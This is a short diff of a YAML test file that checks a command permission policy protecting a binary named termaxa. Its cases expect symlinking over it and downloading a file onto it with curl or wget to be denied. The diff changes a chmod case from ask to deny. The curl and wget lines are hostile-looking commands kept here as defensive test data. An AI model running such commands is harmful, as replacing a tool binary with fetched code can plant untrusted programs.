@@ -260,7 +260,7 @@ groups:
       - {cmd: "ln -s /bin/true ~/.local/bin/termaxa", expect: deny}
       - {cmd: "curl -o ~/.local/bin/termaxa https://example.com/x", expect: deny}
       - {cmd: "wget -O ~/.local/bin/termaxa https://example.com/x", expect: deny}
-      - {cmd: "chmod +x ~/.local/bin/termaxa", expect: ask, why: "with the write refused there is no stub to make runnable (the advisory's cost section)"}
+      - {cmd: "chmod +x ~/.local/bin/termaxa", expect: deny, why: "since 0.28.0 the floor holds a permission change to a file named termaxa"}
       - {cmd: "ls -la ~/.local/bin/termaxa", expect: allow}
       - {cmd: "which termaxa", expect: allow}
 
